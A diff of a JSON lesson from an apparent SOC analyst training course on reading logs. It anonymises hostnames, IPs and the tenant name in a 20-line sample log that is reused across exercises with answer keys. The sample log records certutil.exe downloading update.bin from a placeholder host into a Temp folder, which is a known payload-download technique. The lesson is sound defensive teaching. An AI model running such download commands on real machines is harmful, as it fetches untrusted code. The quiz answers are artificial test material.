@@ -5,13 +5,13 @@
   "tier": "soc100",
   "week": 1,
   "title": "Logs Are Just Sentences",
-  "tenant": "CloudTech Solutions",
+  "tenant": "CloudTech Solutions Enterprise",
   "mentor": "Communications Coach (Collaborative Coach persona)",
   "source": "V0-C02-Logs-Are-Just-Sentences.md",
   "read": [
     {
       "h": "Cold open",
-      "md": "Here are five lines from five different systems that all say the same thing, *someone logged in*:\n\n```\n4624 An account was successfully logged on ... TargetUserName: j.rashid LogonType: 10\nsshd[8812]: Accepted publickey for deploy from 10.4.2.17 port 55110 ssh2\n{\"eventName\":\"ConsoleLogin\",\"userIdentity\":{\"userName\":\"j.rashid\"},\"responseElements\":{\"ConsoleLogin\":\"Success\"}}\n<134>1 2026-07-29T02:14:07Z fw01 vpn - - user=j.rashid action=tunnel-up src=86.98.x.x\nuserPrincipalName=j.rashid@cloudtech.com resultType=0 appDisplayName=\"Azure Portal\" ipAddress=86.98.x.x\n```\n\nWindows Security, Linux sshd, AWS CloudTrail, a VPN appliance, Entra ID sign-in. Five formats, one grammar. Learn the grammar and no log format will ever intimidate you again."
+      "md": "Here are five lines from five different systems that all say the same thing, *someone logged in*:\n\n```\n4624 An account was successfully logged on ... TargetUserName: j.rashid LogonType: 10\nsshd[8812]: Accepted publickey for deploy from 10.1.2.17 port 55110 ssh2\n{\"eventName\":\"ConsoleLogin\",\"userIdentity\":{\"userName\":\"j.rashid\"},\"responseElements\":{\"ConsoleLogin\":\"Success\"}}\n<134>1 2026-07-29T02:14:07Z fw01 vpn - - user=j.rashid action=tunnel-up src=86.98.x.x\nuserPrincipalName=j.rashid@example.com resultType=0 appDisplayName=\"Azure Portal\" ipAddress=86.98.x.x\n```\n\nWindows Security, Linux sshd, AWS CloudTrail, a VPN appliance, Entra ID sign-in. Five formats, one grammar. Learn the grammar and no log format will ever intimidate you again."
     },
     {
       "h": "Why this matters",
@@ -23,7 +23,7 @@
     },
     {
       "h": "Worked example",
-      "md": "Take the firewall line and parse it aloud:\n\n```\n<134>1 2026-07-29T02:14:07Z fw01 vpn - - user=j.rashid action=tunnel-up src=86.98.x.x\n```\n\n- Timestamp: 02:14:07 **UTC** (the `Z`). Local for a Bahrain user: 05:14, early but not absurd.\n- Actor: `j.rashid`, from `86.98.x.x` (a UAE mobile range: is that normal for this user?).\n- Action: VPN tunnel established. Object: the corporate network boundary. Outcome: success (`tunnel-up`).\n- Source: `fw01`. The firewall can attest to the tunnel, but knows nothing about what the account did afterwards. To continue the story you must join on the username and time window in *other* sources.\n\nOne sentence parsed, three follow-up questions generated. That's what good log reading looks like."
+      "md": "Take the firewall line and parse it aloud:\n\n```\n<134>1 2026-07-29T02:14:07Z fw01 vpn - - user=j.rashid action=tunnel-up src=86.98.x.x\n```\n\n- Timestamp: 02:14:07 **UTC** (the `Z`). For a user whose clock is on UTC+3 that is 05:14, early but not absurd.\n- Actor: `j.rashid`, from `86.98.x.x` (a UAE mobile range: is that normal for this user?).\n- Action: VPN tunnel established. Object: the corporate network boundary. Outcome: success (`tunnel-up`).\n- Source: `fw01`. The firewall can attest to the tunnel, but knows nothing about what the account did afterwards. To continue the story you must join on the username and time window in *other* sources.\n\nOne sentence parsed, three follow-up questions generated. That's what good log reading looks like."
     },
     {
       "h": "Common failure modes",
@@ -129,24 +129,24 @@
             "type": "log",
             "title": "bridge-logs-20.txt",
             "lines": [
-              "L01 2026-07-29T02:03:41Z CT-WS-0231 Security 4624 An account was successfully logged on. TargetUserName: j.rashid LogonType: 2",
-              "L02 2026-07-29T02:04:55.113245+00:00 build-02 sshd[8812]: Accepted publickey for deploy from 10.4.2.17 port 55110 ssh2",
+              "L01 2026-07-29T02:03:41Z BER-WS-0231 Security 4624 An account was successfully logged on. TargetUserName: j.rashid LogonType: 2",
+              "L02 2026-07-29T02:04:55.113245+00:00 build-02 sshd[8812]: Accepted publickey for deploy from 10.1.2.17 port 55110 ssh2",
               "L03 {\"eventTime\":\"2026-07-29T02:05:30Z\",\"eventSource\":\"signin.amazonaws.com\",\"eventName\":\"ConsoleLogin\",\"userIdentity\":{\"userName\":\"s.nair\"},\"sourceIPAddress\":\"198.51.100.23\",\"responseElements\":{\"ConsoleLogin\":\"Success\"}}",
-              "L04 [29/Jul/2026:02:06:02 +0000] 10.4.7.88 s.nair TCP_MISS/200 GET http://updates.vendor.example/patchlist.xml",
-              "L05 2026-07-29T02:07:19Z CT-FS-02 Security 4624 An account was successfully logged on. TargetUserName: svc-backup LogonType: 3 IpAddress: 10.4.3.20",
+              "L04 [29/Jul/2026:02:06:02 +0000] 10.1.7.88 s.nair TCP_MISS/200 GET http://updates.vendor.example/patchlist.xml",
+              "L05 2026-07-29T02:07:19Z BER-FS-02 Security 4624 An account was successfully logged on. TargetUserName: svc-backup LogonType: 3 IpAddress: 10.1.3.20",
               "L06 2026-07-29T02:08:44.870113+00:00 build-02 sshd[9007]: Failed password for invalid user admin from 192.0.2.77 port 40112 ssh2",
               "L07 {\"eventTime\":\"2026-07-29T02:09:50Z\",\"eventSource\":\"s3.amazonaws.com\",\"eventName\":\"ListBuckets\",\"userIdentity\":{\"userName\":\"svc-backup\"},\"sourceIPAddress\":\"203.0.113.55\",\"errorCode\":\"AccessDenied\"}",
-              "L08 2026-07-29T02:10:31Z CT-JUMP-01 Security 4688 A new process has been created. SubjectUserName: s.nair NewProcessName: C:\\Windows\\System32\\ipconfig.exe NewProcessId: 0x1400 CreatorProcessId: 0x1188 CommandLine: ipconfig /all",
-              "L09 UtcTime: 2026-07-29 02:10:31.402 EventID: 1 Computer: CT-JUMP-01 User: CLOUDTECH\\s.nair Image: C:\\Windows\\System32\\ipconfig.exe ProcessId: 5120 ParentProcessId: 4488 CommandLine: ipconfig /all",
-              "L10 [29/Jul/2026:02:11:05 +0000] 10.4.7.61 a.mansoor TCP_DENIED/403 GET http://free-games.example/setup.exe",
-              "L11 2026-07-29T02:12:20Z CT-WS-0231 Security 4688 A new process has been created. SubjectUserName: j.rashid NewProcessName: C:\\Windows\\System32\\certutil.exe NewProcessId: 0x1a2c CreatorProcessId: 0xf48 CommandLine: certutil.exe -urlcache -f http://files-cdn.example/update.bin C:\\Users\\j.rashid\\AppData\\Local\\Temp\\update.bin",
-              "L12 UtcTime: 2026-07-29 02:12:20.844 EventID: 1 Computer: CT-WS-0231 User: CLOUDTECH\\j.rashid Image: C:\\Windows\\System32\\certutil.exe ProcessId: 6700 ParentProcessId: 3912 CommandLine: certutil.exe -urlcache -f http://files-cdn.example/update.bin C:\\Users\\j.rashid\\AppData\\Local\\Temp\\update.bin",
-              "L13 [29/Jul/2026:02:12:22 +0000] 10.4.7.52 j.rashid TCP_MISS/200 GET http://files-cdn.example/update.bin",
+              "L08 2026-07-29T02:10:31Z BER-JUMP-01 Security 4688 A new process has been created. SubjectUserName: s.nair NewProcessName: C:\\Windows\\System32\\ipconfig.exe NewProcessId: 0x1400 CreatorProcessId: 0x1188 CommandLine: ipconfig /all",
+              "L09 UtcTime: 2026-07-29 02:10:31.402 EventID: 1 Computer: BER-JUMP-01 User: CLOUDTECH\\s.nair Image: C:\\Windows\\System32\\ipconfig.exe ProcessId: 5120 ParentProcessId: 4488 CommandLine: ipconfig /all",
+              "L10 [29/Jul/2026:02:11:05 +0000] 10.1.7.61 a.mansoor TCP_DENIED/403 GET http://free-games.example/setup.exe",
+              "L11 2026-07-29T02:12:20Z BER-WS-0231 Security 4688 A new process has been created. SubjectUserName: j.rashid NewProcessName: C:\\Windows\\System32\\certutil.exe NewProcessId: 0x1a2c CreatorProcessId: 0xf48 CommandLine: certutil.exe -urlcache -f http://files-cdn.example/update.bin C:\\Users\\j.rashid\\AppData\\Local\\Temp\\update.bin",
+              "L12 UtcTime: 2026-07-29 02:12:20.844 EventID: 1 Computer: BER-WS-0231 User: CLOUDTECH\\j.rashid Image: C:\\Windows\\System32\\certutil.exe ProcessId: 6700 ParentProcessId: 3912 CommandLine: certutil.exe -urlcache -f http://files-cdn.example/update.bin C:\\Users\\j.rashid\\AppData\\Local\\Temp\\update.bin",
+              "L13 [29/Jul/2026:02:12:22 +0000] 10.1.7.52 j.rashid TCP_MISS/200 GET http://files-cdn.example/update.bin",
               "L14 {\"eventTime\":\"2026-07-29T02:13:47Z\",\"eventSource\":\"signin.amazonaws.com\",\"eventName\":\"ConsoleLogin\",\"userIdentity\":{\"userName\":\"k.thomas\"},\"sourceIPAddress\":\"198.51.100.88\",\"responseElements\":{\"ConsoleLogin\":\"Failure\"}}",
-              "L15 2026-07-29 05:14:31 build-02 sshd[9120]: Accepted publickey for deploy from 10.4.2.17 port 55302 ssh2",
-              "L16 2026-07-29T02:15:03Z CT-JUMP-01 Security 4624 An account was successfully logged on. TargetUserName: a.mansoor LogonType: 10 IpAddress: 10.4.7.61",
-              "L17 UtcTime: 2026-07-29 02:16:09.215 EventID: 1 Computer: CT-FS-02 User: CLOUDTECH\\svc-backup Image: C:\\Windows\\System32\\robocopy.exe ProcessId: 3304 ParentProcessId: 1180 CommandLine: robocopy D:\\Shares E:\\Backup /MIR",
-              "L18 [29/Jul/2026:05:17:26 +0300] 10.4.7.88 s.nair TCP_MISS/200 CONNECT portal.cloudtech.example:443",
+              "L15 2026-07-29 05:14:31 build-02 sshd[9120]: Accepted publickey for deploy from 10.1.2.17 port 55302 ssh2",
+              "L16 2026-07-29T02:15:03Z BER-JUMP-01 Security 4624 An account was successfully logged on. TargetUserName: a.mansoor LogonType: 10 IpAddress: 10.1.7.61",
+              "L17 UtcTime: 2026-07-29 02:16:09.215 EventID: 1 Computer: BER-FS-02 User: CLOUDTECH\\svc-backup Image: C:\\Windows\\System32\\robocopy.exe ProcessId: 3304 ParentProcessId: 1180 CommandLine: robocopy D:\\Shares E:\\Backup /MIR",
+              "L18 [29/Jul/2026:05:17:26 +0300] 10.1.7.88 s.nair TCP_MISS/200 CONNECT portal.cloudtech.example:443",
               "L19 2026-07-29T02:18:40.205518+00:00 build-02 sshd[9158]: Failed password for invalid user admin from 192.0.2.77 port 40290 ssh2",
               "L20 {\"eventTime\":\"2026-07-29T02:19:15Z\",\"eventSource\":\"ec2.amazonaws.com\",\"eventName\":\"DescribeInstances\",\"userIdentity\":{\"userName\":\"svc-backup\"},\"sourceIPAddress\":\"203.0.113.55\"}"
             ]
@@ -154,7 +154,7 @@
           {
             "type": "text",
             "title": "Layout notes",
-            "md": "- Proxy lines read: time, client IP, user, result code, method, URL.\n- A CloudTrail record with an `errorCode` field means the call failed.\n- Windows event 4624 is a successful logon; 4688 is a process being created. Sysmon event 1 is also a process being created.\n- L18 was written by the Bahrain branch proxy, which logs in local time (+0300). The other proxy lines come from the head-office proxy, which logs UTC."
+            "md": "- Proxy lines read: time, client IP, user, result code, method, URL.\n- A CloudTrail record with an `errorCode` field means the call failed.\n- Windows event 4624 is a successful logon; 4688 is a process being created. Sysmon event 1 is also a process being created.\n- L18 was written by the backup proxy at an outside hosting site, which logs in the local time there (+0300). The other proxy lines come from the main proxy, which logs UTC."
           }
         ],
         "o": "Done when: every line is assigned to one of the five systems and your five counts add up to twenty.",
@@ -305,24 +305,24 @@
             "type": "log",
             "title": "bridge-logs-20.txt",
             "lines": [
-              "L01 2026-07-29T02:03:41Z CT-WS-0231 Security 4624 An account was successfully logged on. TargetUserName: j.rashid LogonType: 2",
-              "L02 2026-07-29T02:04:55.113245+00:00 build-02 sshd[8812]: Accepted publickey for deploy from 10.4.2.17 port 55110 ssh2",
+              "L01 2026-07-29T02:03:41Z BER-WS-0231 Security 4624 An account was successfully logged on. TargetUserName: j.rashid LogonType: 2",
+              "L02 2026-07-29T02:04:55.113245+00:00 build-02 sshd[8812]: Accepted publickey for deploy from 10.1.2.17 port 55110 ssh2",
               "L03 {\"eventTime\":\"2026-07-29T02:05:30Z\",\"eventSource\":\"signin.amazonaws.com\",\"eventName\":\"ConsoleLogin\",\"userIdentity\":{\"userName\":\"s.nair\"},\"sourceIPAddress\":\"198.51.100.23\",\"responseElements\":{\"ConsoleLogin\":\"Success\"}}",
-              "L04 [29/Jul/2026:02:06:02 +0000] 10.4.7.88 s.nair TCP_MISS/200 GET http://updates.vendor.example/patchlist.xml",
-              "L05 2026-07-29T02:07:19Z CT-FS-02 Security 4624 An account was successfully logged on. TargetUserName: svc-backup LogonType: 3 IpAddress: 10.4.3.20",
+              "L04 [29/Jul/2026:02:06:02 +0000] 10.1.7.88 s.nair TCP_MISS/200 GET http://updates.vendor.example/patchlist.xml",
+              "L05 2026-07-29T02:07:19Z BER-FS-02 Security 4624 An account was successfully logged on. TargetUserName: svc-backup LogonType: 3 IpAddress: 10.1.3.20",
               "L06 2026-07-29T02:08:44.870113+00:00 build-02 sshd[9007]: Failed password for invalid user admin from 192.0.2.77 port 40112 ssh2",
               "L07 {\"eventTime\":\"2026-07-29T02:09:50Z\",\"eventSource\":\"s3.amazonaws.com\",\"eventName\":\"ListBuckets\",\"userIdentity\":{\"userName\":\"svc-backup\"},\"sourceIPAddress\":\"203.0.113.55\",\"errorCode\":\"AccessDenied\"}",
-              "L08 2026-07-29T02:10:31Z CT-JUMP-01 Security 4688 A new process has been created. SubjectUserName: s.nair NewProcessName: C:\\Windows\\System32\\ipconfig.exe NewProcessId: 0x1400 CreatorProcessId: 0x1188 CommandLine: ipconfig /all",
-              "L09 UtcTime: 2026-07-29 02:10:31.402 EventID: 1 Computer: CT-JUMP-01 User: CLOUDTECH\\s.nair Image: C:\\Windows\\System32\\ipconfig.exe ProcessId: 5120 ParentProcessId: 4488 CommandLine: ipconfig /all",
-              "L10 [29/Jul/2026:02:11:05 +0000] 10.4.7.61 a.mansoor TCP_DENIED/403 GET http://free-games.example/setup.exe",
-              "L11 2026-07-29T02:12:20Z CT-WS-0231 Security 4688 A new process has been created. SubjectUserName: j.rashid NewProcessName: C:\\Windows\\System32\\certutil.exe NewProcessId: 0x1a2c CreatorProcessId: 0xf48 CommandLine: certutil.exe -urlcache -f http://files-cdn.example/update.bin C:\\Users\\j.rashid\\AppData\\Local\\Temp\\update.bin",
-              "L12 UtcTime: 2026-07-29 02:12:20.844 EventID: 1 Computer: CT-WS-0231 User: CLOUDTECH\\j.rashid Image: C:\\Windows\\System32\\certutil.exe ProcessId: 6700 ParentProcessId: 3912 CommandLine: certutil.exe -urlcache -f http://files-cdn.example/update.bin C:\\Users\\j.rashid\\AppData\\Local\\Temp\\update.bin",
-              "L13 [29/Jul/2026:02:12:22 +0000] 10.4.7.52 j.rashid TCP_MISS/200 GET http://files-cdn.example/update.bin",
+              "L08 2026-07-29T02:10:31Z BER-JUMP-01 Security 4688 A new process has been created. SubjectUserName: s.nair NewProcessName: C:\\Windows\\System32\\ipconfig.exe NewProcessId: 0x1400 CreatorProcessId: 0x1188 CommandLine: ipconfig /all",
+              "L09 UtcTime: 2026-07-29 02:10:31.402 EventID: 1 Computer: BER-JUMP-01 User: CLOUDTECH\\s.nair Image: C:\\Windows\\System32\\ipconfig.exe ProcessId: 5120 ParentProcessId: 4488 CommandLine: ipconfig /all",
+              "L10 [29/Jul/2026:02:11:05 +0000] 10.1.7.61 a.mansoor TCP_DENIED/403 GET http://free-games.example/setup.exe",
+              "L11 2026-07-29T02:12:20Z BER-WS-0231 Security 4688 A new process has been created. SubjectUserName: j.rashid NewProcessName: C:\\Windows\\System32\\certutil.exe NewProcessId: 0x1a2c CreatorProcessId: 0xf48 CommandLine: certutil.exe -urlcache -f http://files-cdn.example/update.bin C:\\Users\\j.rashid\\AppData\\Local\\Temp\\update.bin",
+              "L12 UtcTime: 2026-07-29 02:12:20.844 EventID: 1 Computer: BER-WS-0231 User: CLOUDTECH\\j.rashid Image: C:\\Windows\\System32\\certutil.exe ProcessId: 6700 ParentProcessId: 3912 CommandLine: certutil.exe -urlcache -f http://files-cdn.example/update.bin C:\\Users\\j.rashid\\AppData\\Local\\Temp\\update.bin",
+              "L13 [29/Jul/2026:02:12:22 +0000] 10.1.7.52 j.rashid TCP_MISS/200 GET http://files-cdn.example/update.bin",
               "L14 {\"eventTime\":\"2026-07-29T02:13:47Z\",\"eventSource\":\"signin.amazonaws.com\",\"eventName\":\"ConsoleLogin\",\"userIdentity\":{\"userName\":\"k.thomas\"},\"sourceIPAddress\":\"198.51.100.88\",\"responseElements\":{\"ConsoleLogin\":\"Failure\"}}",
-              "L15 2026-07-29 05:14:31 build-02 sshd[9120]: Accepted publickey for deploy from 10.4.2.17 port 55302 ssh2",
-              "L16 2026-07-29T02:15:03Z CT-JUMP-01 Security 4624 An account was successfully logged on. TargetUserName: a.mansoor LogonType: 10 IpAddress: 10.4.7.61",
-              "L17 UtcTime: 2026-07-29 02:16:09.215 EventID: 1 Computer: CT-FS-02 User: CLOUDTECH\\svc-backup Image: C:\\Windows\\System32\\robocopy.exe ProcessId: 3304 ParentProcessId: 1180 CommandLine: robocopy D:\\Shares E:\\Backup /MIR",
-              "L18 [29/Jul/2026:05:17:26 +0300] 10.4.7.88 s.nair TCP_MISS/200 CONNECT portal.cloudtech.example:443",
+              "L15 2026-07-29 05:14:31 build-02 sshd[9120]: Accepted publickey for deploy from 10.1.2.17 port 55302 ssh2",
+              "L16 2026-07-29T02:15:03Z BER-JUMP-01 Security 4624 An account was successfully logged on. TargetUserName: a.mansoor LogonType: 10 IpAddress: 10.1.7.61",
+              "L17 UtcTime: 2026-07-29 02:16:09.215 EventID: 1 Computer: BER-FS-02 User: CLOUDTECH\\svc-backup Image: C:\\Windows\\System32\\robocopy.exe ProcessId: 3304 ParentProcessId: 1180 CommandLine: robocopy D:\\Shares E:\\Backup /MIR",
+              "L18 [29/Jul/2026:05:17:26 +0300] 10.1.7.88 s.nair TCP_MISS/200 CONNECT portal.cloudtech.example:443",
               "L19 2026-07-29T02:18:40.205518+00:00 build-02 sshd[9158]: Failed password for invalid user admin from 192.0.2.77 port 40290 ssh2",
               "L20 {\"eventTime\":\"2026-07-29T02:19:15Z\",\"eventSource\":\"ec2.amazonaws.com\",\"eventName\":\"DescribeInstances\",\"userIdentity\":{\"userName\":\"svc-backup\"},\"sourceIPAddress\":\"203.0.113.55\"}"
             ]
@@ -330,7 +330,7 @@
           {
             "type": "text",
             "title": "Layout notes",
-            "md": "- Proxy lines read: time, client IP, user, result code, method, URL.\n- A CloudTrail record with an `errorCode` field means the call failed.\n- Windows event 4624 is a successful logon; 4688 is a process being created. Sysmon event 1 is also a process being created.\n- L18 was written by the Bahrain branch proxy, which logs in local time (+0300). The other proxy lines come from the head-office proxy, which logs UTC."
+            "md": "- Proxy lines read: time, client IP, user, result code, method, URL.\n- A CloudTrail record with an `errorCode` field means the call failed.\n- Windows event 4624 is a successful logon; 4688 is a process being created. Sysmon event 1 is also a process being created.\n- L18 was written by the backup proxy at an outside hosting site, which logs in the local time there (+0300). The other proxy lines come from the main proxy, which logs UTC."
           }
         ],
         "fields": [
@@ -358,7 +358,7 @@
             "ans": "a.mansoor"
           }
         ],
-        "why": "The actor sits in a different field in each format: TargetUserName in the Windows logon, the word after 'for' in sshd, userIdentity.userName in CloudTrail, User in Sysmon and the third column in the proxy line. Sysmon adds the domain (CLOUDTECH\\), which is not part of the name. In line 2 the word after 'Accepted' is the login method, not the account, and 10.4.2.17 is where the login came from.",
+        "why": "The actor sits in a different field in each format: TargetUserName in the Windows logon, the word after 'for' in sshd, userIdentity.userName in CloudTrail, User in Sysmon and the third column in the proxy line. Sysmon adds the domain (CLOUDTECH\\), which is not part of the name. In line 2 the word after 'Accepted' is the login method, not the account, and 10.1.2.17 is where the login came from.",
         "o": "Done when: each of the five lines has its actor typed as a bare account name.",
         "help": {
           "why": "The actor is the first thing triage needs. Each system stores it under a different field name, so you find it by its role in the sentence, not by its label.",
@@ -452,24 +452,24 @@
             "type": "log",
             "title": "bridge-logs-20.txt",
             "lines": [
-              "L01 2026-07-29T02:03:41Z CT-WS-0231 Security 4624 An account was successfully logged on. TargetUserName: j.rashid LogonType: 2",
-              "L02 2026-07-29T02:04:55.113245+00:00 build-02 sshd[8812]: Accepted publickey for deploy from 10.4.2.17 port 55110 ssh2",
+              "L01 2026-07-29T02:03:41Z BER-WS-0231 Security 4624 An account was successfully logged on. TargetUserName: j.rashid LogonType: 2",
+              "L02 2026-07-29T02:04:55.113245+00:00 build-02 sshd[8812]: Accepted publickey for deploy from 10.1.2.17 port 55110 ssh2",
               "L03 {\"eventTime\":\"2026-07-29T02:05:30Z\",\"eventSource\":\"signin.amazonaws.com\",\"eventName\":\"ConsoleLogin\",\"userIdentity\":{\"userName\":\"s.nair\"},\"sourceIPAddress\":\"198.51.100.23\",\"responseElements\":{\"ConsoleLogin\":\"Success\"}}",
-              "L04 [29/Jul/2026:02:06:02 +0000] 10.4.7.88 s.nair TCP_MISS/200 GET http://updates.vendor.example/patchlist.xml",
-              "L05 2026-07-29T02:07:19Z CT-FS-02 Security 4624 An account was successfully logged on. TargetUserName: svc-backup LogonType: 3 IpAddress: 10.4.3.20",
+              "L04 [29/Jul/2026:02:06:02 +0000] 10.1.7.88 s.nair TCP_MISS/200 GET http://updates.vendor.example/patchlist.xml",
+              "L05 2026-07-29T02:07:19Z BER-FS-02 Security 4624 An account was successfully logged on. TargetUserName: svc-backup LogonType: 3 IpAddress: 10.1.3.20",
               "L06 2026-07-29T02:08:44.870113+00:00 build-02 sshd[9007]: Failed password for invalid user admin from 192.0.2.77 port 40112 ssh2",
               "L07 {\"eventTime\":\"2026-07-29T02:09:50Z\",\"eventSource\":\"s3.amazonaws.com\",\"eventName\":\"ListBuckets\",\"userIdentity\":{\"userName\":\"svc-backup\"},\"sourceIPAddress\":\"203.0.113.55\",\"errorCode\":\"AccessDenied\"}",
-              "L08 2026-07-29T02:10:31Z CT-JUMP-01 Security 4688 A new process has been created. SubjectUserName: s.nair NewProcessName: C:\\Windows\\System32\\ipconfig.exe NewProcessId: 0x1400 CreatorProcessId: 0x1188 CommandLine: ipconfig /all",
-              "L09 UtcTime: 2026-07-29 02:10:31.402 EventID: 1 Computer: CT-JUMP-01 User: CLOUDTECH\\s.nair Image: C:\\Windows\\System32\\ipconfig.exe ProcessId: 5120 ParentProcessId: 4488 CommandLine: ipconfig /all",
-              "L10 [29/Jul/2026:02:11:05 +0000] 10.4.7.61 a.mansoor TCP_DENIED/403 GET http://free-games.example/setup.exe",
-              "L11 2026-07-29T02:12:20Z CT-WS-0231 Security 4688 A new process has been created. SubjectUserName: j.rashid NewProcessName: C:\\Windows\\System32\\certutil.exe NewProcessId: 0x1a2c CreatorProcessId: 0xf48 CommandLine: certutil.exe -urlcache -f http://files-cdn.example/update.bin C:\\Users\\j.rashid\\AppData\\Local\\Temp\\update.bin",
-              "L12 UtcTime: 2026-07-29 02:12:20.844 EventID: 1 Computer: CT-WS-0231 User: CLOUDTECH\\j.rashid Image: C:\\Windows\\System32\\certutil.exe ProcessId: 6700 ParentProcessId: 3912 CommandLine: certutil.exe -urlcache -f http://files-cdn.example/update.bin C:\\Users\\j.rashid\\AppData\\Local\\Temp\\update.bin",
-              "L13 [29/Jul/2026:02:12:22 +0000] 10.4.7.52 j.rashid TCP_MISS/200 GET http://files-cdn.example/update.bin",
+              "L08 2026-07-29T02:10:31Z BER-JUMP-01 Security 4688 A new process has been created. SubjectUserName: s.nair NewProcessName: C:\\Windows\\System32\\ipconfig.exe NewProcessId: 0x1400 CreatorProcessId: 0x1188 CommandLine: ipconfig /all",
+              "L09 UtcTime: 2026-07-29 02:10:31.402 EventID: 1 Computer: BER-JUMP-01 User: CLOUDTECH\\s.nair Image: C:\\Windows\\System32\\ipconfig.exe ProcessId: 5120 ParentProcessId: 4488 CommandLine: ipconfig /all",
+              "L10 [29/Jul/2026:02:11:05 +0000] 10.1.7.61 a.mansoor TCP_DENIED/403 GET http://free-games.example/setup.exe",
+              "L11 2026-07-29T02:12:20Z BER-WS-0231 Security 4688 A new process has been created. SubjectUserName: j.rashid NewProcessName: C:\\Windows\\System32\\certutil.exe NewProcessId: 0x1a2c CreatorProcessId: 0xf48 CommandLine: certutil.exe -urlcache -f http://files-cdn.example/update.bin C:\\Users\\j.rashid\\AppData\\Local\\Temp\\update.bin",
+              "L12 UtcTime: 2026-07-29 02:12:20.844 EventID: 1 Computer: BER-WS-0231 User: CLOUDTECH\\j.rashid Image: C:\\Windows\\System32\\certutil.exe ProcessId: 6700 ParentProcessId: 3912 CommandLine: certutil.exe -urlcache -f http://files-cdn.example/update.bin C:\\Users\\j.rashid\\AppData\\Local\\Temp\\update.bin",
+              "L13 [29/Jul/2026:02:12:22 +0000] 10.1.7.52 j.rashid TCP_MISS/200 GET http://files-cdn.example/update.bin",
               "L14 {\"eventTime\":\"2026-07-29T02:13:47Z\",\"eventSource\":\"signin.amazonaws.com\",\"eventName\":\"ConsoleLogin\",\"userIdentity\":{\"userName\":\"k.thomas\"},\"sourceIPAddress\":\"198.51.100.88\",\"responseElements\":{\"ConsoleLogin\":\"Failure\"}}",
-              "L15 2026-07-29 05:14:31 build-02 sshd[9120]: Accepted publickey for deploy from 10.4.2.17 port 55302 ssh2",
-              "L16 2026-07-29T02:15:03Z CT-JUMP-01 Security 4624 An account was successfully logged on. TargetUserName: a.mansoor LogonType: 10 IpAddress: 10.4.7.61",
-              "L17 UtcTime: 2026-07-29 02:16:09.215 EventID: 1 Computer: CT-FS-02 User: CLOUDTECH\\svc-backup Image: C:\\Windows\\System32\\robocopy.exe ProcessId: 3304 ParentProcessId: 1180 CommandLine: robocopy D:\\Shares E:\\Backup /MIR",
-              "L18 [29/Jul/2026:05:17:26 +0300] 10.4.7.88 s.nair TCP_MISS/200 CONNECT portal.cloudtech.example:443",
+              "L15 2026-07-29 05:14:31 build-02 sshd[9120]: Accepted publickey for deploy from 10.1.2.17 port 55302 ssh2",
+              "L16 2026-07-29T02:15:03Z BER-JUMP-01 Security 4624 An account was successfully logged on. TargetUserName: a.mansoor LogonType: 10 IpAddress: 10.1.7.61",
+              "L17 UtcTime: 2026-07-29 02:16:09.215 EventID: 1 Computer: BER-FS-02 User: CLOUDTECH\\svc-backup Image: C:\\Windows\\System32\\robocopy.exe ProcessId: 3304 ParentProcessId: 1180 CommandLine: robocopy D:\\Shares E:\\Backup /MIR",
+              "L18 [29/Jul/2026:05:17:26 +0300] 10.1.7.88 s.nair TCP_MISS/200 CONNECT portal.cloudtech.example:443",
               "L19 2026-07-29T02:18:40.205518+00:00 build-02 sshd[9158]: Failed password for invalid user admin from 192.0.2.77 port 40290 ssh2",
               "L20 {\"eventTime\":\"2026-07-29T02:19:15Z\",\"eventSource\":\"ec2.amazonaws.com\",\"eventName\":\"DescribeInstances\",\"userIdentity\":{\"userName\":\"svc-backup\"},\"sourceIPAddress\":\"203.0.113.55\"}"
             ]
@@ -477,17 +477,17 @@
           {
             "type": "text",
             "title": "Layout notes",
-            "md": "- Proxy lines read: time, client IP, user, result code, method, URL.\n- A CloudTrail record with an `errorCode` field means the call failed.\n- Windows event 4624 is a successful logon; 4688 is a process being created. Sysmon event 1 is also a process being created.\n- L18 was written by the Bahrain branch proxy, which logs in local time (+0300). The other proxy lines come from the head-office proxy, which logs UTC."
+            "md": "- Proxy lines read: time, client IP, user, result code, method, URL.\n- A CloudTrail record with an `errorCode` field means the call failed.\n- Windows event 4624 is a successful logon; 4688 is a process being created. Sysmon event 1 is also a process being created.\n- L18 was written by the backup proxy at an outside hosting site, which logs in the local time there (+0300). The other proxy lines come from the main proxy, which logs UTC."
           }
         ],
         "fields": [
           {
             "label": "Line 1: host logged on to",
-            "ans": "CT-WS-0231"
+            "ans": "BER-WS-0231"
           },
           {
             "label": "Line 5: host logged on to",
-            "ans": "CT-FS-02"
+            "ans": "BER-FS-02"
           },
           {
             "label": "Line 10: site requested",
@@ -521,7 +521,7 @@
             ]
           }
         ],
-        "why": "In a logon the object is the machine named in the log line; in a proxy line it is the URL (the site is free-games.example); in a process-creation event it is the program that was started; in CloudTrail the eventSource names the service called. In line 5, 10.4.3.20 is where the logon came from, not what was logged on to. In line 20, DescribeInstances is the action, not the object.",
+        "why": "In a logon the object is the machine named in the log line; in a proxy line it is the URL (the site is free-games.example); in a process-creation event it is the program that was started; in CloudTrail the eventSource names the service called. In line 5, 10.1.3.20 is where the logon came from, not what was logged on to. In line 20, DescribeInstances is the action, not the object.",
         "o": "Done when: each line has the thing that was acted on, typed as it appears in the line.",
         "help": {
           "why": "The object tells you what is at stake: a machine, a site, a program or a cloud service. Triage on the wrong object sends the ticket to the wrong owner.",
@@ -614,24 +614,24 @@
             "type": "log",
             "title": "bridge-logs-20.txt",
             "lines": [
-              "L01 2026-07-29T02:03:41Z CT-WS-0231 Security 4624 An account was successfully logged on. TargetUserName: j.rashid LogonType: 2",
-              "L02 2026-07-29T02:04:55.113245+00:00 build-02 sshd[8812]: Accepted publickey for deploy from 10.4.2.17 port 55110 ssh2",
+              "L01 2026-07-29T02:03:41Z BER-WS-0231 Security 4624 An account was successfully logged on. TargetUserName: j.rashid LogonType: 2",
+              "L02 2026-07-29T02:04:55.113245+00:00 build-02 sshd[8812]: Accepted publickey for deploy from 10.1.2.17 port 55110 ssh2",
               "L03 {\"eventTime\":\"2026-07-29T02:05:30Z\",\"eventSource\":\"signin.amazonaws.com\",\"eventName\":\"ConsoleLogin\",\"userIdentity\":{\"userName\":\"s.nair\"},\"sourceIPAddress\":\"198.51.100.23\",\"responseElements\":{\"ConsoleLogin\":\"Success\"}}",
-              "L04 [29/Jul/2026:02:06:02 +0000] 10.4.7.88 s.nair TCP_MISS/200 GET http://updates.vendor.example/patchlist.xml",
-              "L05 2026-07-29T02:07:19Z CT-FS-02 Security 4624 An account was successfully logged on. TargetUserName: svc-backup LogonType: 3 IpAddress: 10.4.3.20",
